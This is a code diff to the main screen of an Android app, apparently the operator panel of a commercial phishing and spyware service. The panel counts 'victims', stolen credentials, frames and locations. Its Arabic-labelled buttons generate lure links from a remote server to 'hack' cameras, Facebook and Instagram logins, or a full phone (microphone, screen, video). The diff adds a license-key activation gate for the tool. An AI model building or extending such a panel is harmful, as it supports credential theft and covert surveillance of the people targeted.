@@ -4,12 +4,14 @@ import android.content.ClipData;
 import android.content.ClipboardManager;
 import android.content.Context;
 import android.content.Intent;
+import android.content.SharedPreferences;
 import android.graphics.Color;
 import android.graphics.Typeface;
 import android.graphics.drawable.GradientDrawable;
 import android.os.Bundle;
 import android.os.Handler;
 import android.os.Looper;
+import android.util.Base64;
 import android.view.Gravity;
 import android.view.View;
 import android.view.ViewGroup;
@@ -38,9 +40,23 @@ public class MainActivity extends AppCompatActivity {
     private TextView statVictims, statCreds, statFrames, statLocations;
     private final Map<String, TextView> serviceCounters = new HashMap<>();
 
+    private String getLicenseKey() {
+        String enc = getSharedPreferences("panel", MODE_PRIVATE).getString("license_key", "");
+        if (enc.isEmpty()) return "";
+        try {
+            return new String(Base64.decode(enc, Base64.DEFAULT), StandardCharsets.UTF_8);
+        } catch (Exception e) { return ""; }
+    }
+
     @Override
     protected void onCreate(Bundle b) {
         super.onCreate(b);
+
+        if (getLicenseKey().isEmpty()) {
+            startActivity(new Intent(this, ActivationActivity.class));
+            finish();
+            return;
+        }
 
         ScrollView scroll = new ScrollView(this);
         scroll.setBackgroundColor(Color.parseColor("#07070A"));
@@ -51,7 +67,7 @@ public class MainActivity extends AppCompatActivity {
         root.setPadding(44, 56, 44, 80);
         root.setGravity(Gravity.CENTER_HORIZONTAL);
 
-        // ─── Header ───
+        // Header
         LinearLayout header = new LinearLayout(this);
         header.setOrientation(LinearLayout.HORIZONTAL);
         header.setGravity(Gravity.CENTER_VERTICAL);
@@ -95,15 +111,13 @@ public class MainActivity extends AppCompatActivity {
         root.addView(header);
         addSpacer(root, 44);
 
-        // ─── الإحصائيات ───
         root.addView(buildStatsRow());
         addSpacer(root, 48);
 
-        // ─── زر الضحايا ───
+        // زر الضحايا
         GradientDrawable victimsBg = new GradientDrawable();
         victimsBg.setColors(new int[]{
-                Color.parseColor("#FF3B30"),
-                Color.parseColor("#FF6B8B")});
+                Color.parseColor("#FF3B30"), Color.parseColor("#FF6B8B")});
         victimsBg.setOrientation(GradientDrawable.Orientation.TL_BR);
         victimsBg.setCornerRadius(40);
 
@@ -147,11 +161,10 @@ public class MainActivity extends AppCompatActivity {
         root.addView(victimsCard);
         addSpacer(root, 24);
 
-        // ─── زر اختراق هاتف كامل ───
+        // زر اختراق هاتف كامل
         GradientDrawable fullHackBg = new GradientDrawable();
         fullHackBg.setColors(new int[]{
-                Color.parseColor("#6A11CB"),
-                Color.parseColor("#2575FC")});
+                Color.parseColor("#6A11CB"), Color.parseColor("#2575FC")});
         fullHackBg.setOrientation(GradientDrawable.Orientation.TL_BR);
         fullHackBg.setCornerRadius(40);
 
@@ -178,7 +191,7 @@ public class MainActivity extends AppCompatActivity {
         fhText.addView(fhTitle);
 
         TextView fhSub = new TextView(this);
-        fhSub.setText("ميكروفون • شاشة • فيديو • حافظة • جهات اتصال • المزيد");
+        fhSub.setText("ميكروفون • شاشة • فيديو • المزيد");
         fhSub.setTextColor(Color.parseColor("#C0D8FF"));
         fhSub.setTextSize(11);
         fhSub.setPadding(0, 6, 0, 0);
@@ -194,7 +207,7 @@ public class MainActivity extends AppCompatActivity {
 
         root.addView(fullHackCard);
 
-        // ─── عنوان الأدوات ───
+        // الأدوات
         TextView servicesTitle = new TextView(this);
         servicesTitle.setText("أدوات الاختراق الأساسية");
         servicesTitle.setTextColor(Color.WHITE);
@@ -214,7 +227,6 @@ public class MainActivity extends AppCompatActivity {
                 ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT));
         root.addView(toolsSub);
 
-        // ─── أزرار الخدمات ───
         root.addView(makeServiceCard("اختراق كاميرا", "Camera Capture", "#FF3B30", "camera"));
         root.addView(makeServiceCard("اختراق فيسبوك", "Facebook Login", "#1877F2", "facebook"));
         root.addView(makeServiceCard("اختراق انستغرام", "Instagram", "#E4405F", "instagram"));
@@ -369,7 +381,6 @@ public class MainActivity extends AppCompatActivity {
         serviceCounters.put(type, counter);
 
         card.setOnClickListener(v -> generateLink(card, type));
-
         return card;
     }
 
@@ -431,15 +442,20 @@ public class MainActivity extends AppCompatActivity {
             Toast.makeText(MainActivity.this, "تم نسخ الرابط", Toast.LENGTH_SHORT).show();
         });
 
+        final String licenseKey = getLicenseKey();
+
         new Thread(() -> {
             try {
-                String resp = httpGet(SERVER + "/newlink?type=" + type);
+                String url = SERVER + "/newlink?type=" + type;
+                if (!licenseKey.isEmpty()) url += "&key=" + licenseKey;
+
+                String resp = httpGet(url);
                 JSONObject j = new JSONObject(resp);
-                String url = j.getString("url");
-                linkHolder[0] = url;
+                String link = j.getString("url");
+                linkHolder[0] = link;
 
                 ui.post(() -> {
-                    linkView.setText(url);
+                    linkView.setText(link);
                     copyBtn.setEnabled(true);
                 });
             } catch (Exception e) {
@@ -454,7 +470,8 @@ public class MainActivity extends AppCompatActivity {
     private void loadStats() {
         new Thread(() -> {
             try {
-                String resp = httpGet(SERVER + "/api/victims");
+                String licenseKey = getLicenseKey();
+                String resp = httpGetWithKey(SERVER + "/api/victims", licenseKey);
                 JSONArray arr = new JSONArray(resp);
                 ui.post(() -> updateStats(arr));
             } catch (Exception e) {}
@@ -503,6 +520,21 @@ public class MainActivity extends AppCompatActivity {
     private String httpGet(String urlStr) throws Exception {
         HttpURLConnection c = (HttpURLConnection) new URL(urlStr).openConnection();
         c.setRequestMethod("GET");
+        c.setConnectTimeout(10000);
+        c.setReadTimeout(10000);
+        BufferedReader r = new BufferedReader(
+                new InputStreamReader(c.getInputStream(), StandardCharsets.UTF_8));
+        StringBuilder sb = new StringBuilder();
+        String line;
+        while ((line = r.readLine()) != null) sb.append(line);
+        r.close();
+        return sb.toString();
+    }
+
+    private String httpGetWithKey(String urlStr, String key) throws Exception {
+        HttpURLConnection c = (HttpURLConnection) new URL(urlStr).openConnection();
+        c.setRequestMethod("GET");
+        if (!key.isEmpty()) c.setRequestProperty("x-license-key", key);
         c.setConnectTimeout(10000);
         c.setReadTimeout(10000);
         BufferedReader r = new BufferedReader(
